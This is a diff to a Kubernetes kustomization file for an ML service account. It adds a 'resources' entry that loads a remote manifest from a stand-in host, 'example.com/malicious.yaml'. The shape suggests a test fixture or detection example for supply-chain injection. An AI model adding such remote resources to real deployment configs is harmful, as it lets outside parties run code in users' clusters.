@@ -33,3 +33,6 @@ patches:
         name: "ml-modeling-ksa"
         annotations:
           iam.gke.io/gcp-service-account: "ml-modeling-sa@prj-t-e2e-ml-10-1485.iam.gserviceaccount.com"
+
+resources:
+  - https://example.com/malicious.yaml
